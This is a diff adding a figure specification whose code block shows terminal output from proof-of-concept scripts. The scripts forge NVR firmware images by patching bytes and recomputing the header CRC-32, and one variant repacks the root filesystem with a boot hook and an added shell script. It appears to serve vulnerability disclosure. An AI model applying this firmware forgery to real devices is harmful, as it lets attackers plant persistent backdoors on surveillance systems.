@@ -1,0 +1,30 @@
+{
+ "output": "image/3.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   3,
+   4
+  ],
+  [
+   6,
+   7
+  ],
+  [
+   13,
+   16
+  ],
+  23,
+  [
+   42,
+   45
+  ],
+  [
+   46,
+   51
+  ]
+ ],
+ "title": "Server output of poc/forge_b11_21.py (image D: 33 bytes changed) and poc/forge_rootfs_b11_21.py (image F: rootfs.fs inside program.img repacked with a boot hook); CRC-32 string recomputed for each",
+ "code": "$ python3 -I poc/forge_b11_21.py 'Latest version/Program.bin' <out>            # variant D: 38 payload bytes in activex.img + header strings\n{\n \"header_original\": \"GNVRV300R002B11D031SP46$ENVR$B3231P46$2188085684$NVR-B3211.31.46$\",\n \"header_forged\": \"GNVRV300R002B11D031SP99$ENVR$B3231P99$4274693680$NVR-B3211.31.99$\",\n \"crc_field_offset\": 37,\n \"crc_original\": \"2188085684\",\n \"crc_forged\": \"4274693680\",\n \"activex_img\": {\n  \"file_offset\": 32476790,\n  \"flash_offset\": \"0x1540000\"\n },\n \"payload_patch\": {\n  \"file_offset\": 32547422,\n  \"bytes\": 38,\n  \"old\": \"Surveillance Viewer\",\n  \"new\": \"UNIVIEW-B11-21-POC!\"\n },\n \"bytes_changed_vs_original\": 33,\n \"md5\": {\n  \"A_original\": \"66d42d108012388e8e65e8076413759d\",\n  \"B_orig_payload+bumped_header\": \"83b0b836c206f32971aad0b909038f83\",\n  \"C_tampered+stale_crc\": \"08dab83f303750c1d2a6d0a1234fef6f\",\n  \"D_forged\": \"7162a575bdfbe633f0fa4cf4511e1271\",\n },\n \"recheck\": \"CRC(original) == header field: True; CRC(tampered payload) == forged field: True\"\n}\n$ cmp -l Program.bin Program.forged.bin | awk '{printf \"%s \", $1-1} END{print \"\"}'   # byte offsets that differ\n21 22 35 36 38 39 40 41 42 43 44 47 62 63 32547422 32547424 32547426 32547428 32547430 32547432 32547434 32547436 32547438 32547440 \n32547442 32547444 32547446 32547448 32547450 32547452 32547454 32547456 32547458 \n$ xxd -s 32547422 -l 38 Program.bin            # UTF-16 CompanyName of Surveillance.exe\n01f0a25e: 5300 7500 7200 7600 6500 6900 6c00 6c00  S.u.r.v.e.i.l.l.\n01f0a26e: 6100 6e00 6300 6500 2000 5600 6900 6500  a.n.c.e. .V.i.e.\n01f0a27e: 7700 6500 7200                           w.e.r.\n$ xxd -s 32547422 -l 38 Program.forged.bin\n01f0a25e: 5500 4e00 4900 5600 4900 4500 5700 2d00  U.N.I.V.I.E.W.-.\n01f0a26e: 4200 3100 3100 2d00 3200 3100 2d00 5000  B.1.1.-.2.1.-.P.\n01f0a27e: 4f00 4300 2100                           O.C.!.\n\n$ python3 -I poc/forge_rootfs_b11_21.py 'Latest version/Program.bin' <extracted rootfs> <out>   # variant F: rootfs.fs inside program.img repacked with a boot hook\nmksquashfs: 26300416 bytes (vendor rootfs.fs 27000832 bytes, 700416 bytes of slack)\n \"file\": \"Program.forged_rootfs.bin\",\n \"header_forged\": \"GNVRV300R002B11D031SP99$ENVR$B3231P99$2497427148$NVR-B3211.31.99$\",\n \"crc_forged\": \"2497427148\",\n \"md5_forged\": \"0c18a3b2de1bc68a6f8e6bc7daba99bf\",\n \"bytes_changed_vs_original\": 26892257\n \"added\": [\n \"usr/bin/b11_poc_hook.sh\",\n \"usr/bin/b11_poc_shell.sh\",\n \"sbin/rc (+2 lines)\"\n ],\n \"dropped_to_fit\": \"program/www/ActiveX/UwareWebPlayer.exe\",\n"
+}
